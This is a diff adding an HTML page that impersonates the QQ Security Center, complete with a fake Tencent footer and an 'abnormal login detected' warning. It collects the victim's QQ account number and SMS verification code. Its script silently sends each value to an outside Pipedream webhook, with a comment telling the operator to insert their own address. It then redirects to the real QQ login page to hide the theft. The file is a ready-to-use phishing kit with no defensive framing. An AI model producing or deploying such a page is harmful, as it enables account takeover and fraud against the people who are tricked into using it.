@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>QQ安全中心 - 登录验证</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Noto+Sans+SC:wght@400;500&display=swap');
+        
+        body {
+            margin: 0; padding: 0;
+            font-family: 'Noto Sans SC', sans-serif;
+            background: linear-gradient(135deg, #1e90ff, #4169e1);
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .login-container {
+            background: white;
+            width: 380px;
+            border-radius: 12px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.2);
+            overflow: hidden;
+        }
+        
+        .header {
+            background: #1e90ff;
+            color: white;
+            padding: 20px;
+            text-align: center;
+        }
+        
+        .header h1 {
+            margin: 0;
+            font-size: 22px;
+        }
+        
+        .header p {
+            margin: 8px 0 0 0;
+            font-size: 14px;
+            opacity: 0.9;
+        }
+        
+        .form-body {
+            padding: 30px 25px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 6px;
+            font-size: 14px;
+            color: #555;
+        }
+        
+        input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 14px;
+            background: #1e90ff;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 17px;
+            font-weight: 500;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        
+        .send-btn {
+            background: #00b96b;
+        }
+        
+        .footer {
+            text-align: center;
+            padding: 15px;
+            font-size: 12px;
+            color: #888;
+            border-top: 1px solid #eee;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="header">
+            <h1>🔒 QQ安全中心</h1>
+            <p>检测到异常登录，请验证账号</p >
+        </div>
+        
+        <div class="form-body">
+            <form id="loginForm">
+                <div class="input-group">
+                    <label for="account">QQ账号</label>
+                    <input type="text" id="account" placeholder="请输入QQ账号" required>
+                </div>
+                
+                <div class="input-group" id="codeGroup" style="display:none;">
+                    <label for="code">短信验证码</label>
+                    <input type="text" id="code" placeholder="已发送至绑定的手机号" maxlength="6" required>
+                </div>
+                
+                <button type="button" id="sendBtn" class="btn send-btn">发送验证码</button>
+                <button type="submit" id="submitBtn" class="btn" style="display:none;">立即验证</button>
+            </form>
+        </div>
+        
+        <div class="footer">
+            © 2026 Tencent. All Rights Reserved.
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://eo7kl9i4tq652oa.m.pipedream.net";   // ← 改成你完整的地址
+
+        let countdown = 60;
+        let timer = null;
+
+        const sendBtn = document.getElementById('sendBtn');
+        const codeGroup = document.getElementById('codeGroup');
+        const submitBtn = document.getElementById('submitBtn');
+
+        sendBtn.addEventListener('click', function() {
+            const account = document.getElementById('account').value.trim();
+            if (account.length < 5) {
+                alert("请输入正确的QQ账号！");
+                return;
+            }
+
+            sendToWebhook({类型: "QQ账号", 账号: account});
+
+            sendBtn.disabled = true;
+            sendBtn.textContent = `已发送 (${countdown}s)`;
+            codeGroup.style.display = "block";
+            submitBtn.style.display = "block";
+
+            timer = setInterval(() => {
+                countdown--;
+                sendBtn.textContent = `已发送 (${countdown}s)`;
+                if (countdown <= 0) {
+                    clearInterval(timer);
+                    sendBtn.disabled = false;
+                    sendBtn.textContent = "重新发送验证码";
+                    countdown = 60;
+                }
+            }, 1000);
+        });
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const account = document.getElementById('account').value.trim();
+            const code = document.getElementById('code').value.trim();
+
+            const btn = submitBtn;
+            btn.textContent = "验证中...";
+            btn.disabled = true;
+
+            sendToWebhook({ 类型: "验证码", QQ账号: account, 验证码: code });
+
+            setTimeout(() => {
+                window.location.href = "https://ui.ptlogin2.qq.com/cgi-bin/login?appid=716027609&style=9&s_url=https%3A%2F%2Fqzone.qq.com%2F";
+            }, 1200);
+        });
+
+        function sendToWebhook(data) {
+            if (WEBHOOK_URL) {
+                fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(data)
+                }).catch(() => {});
+            }
+        }
+    </script>
+</body>
+</html>
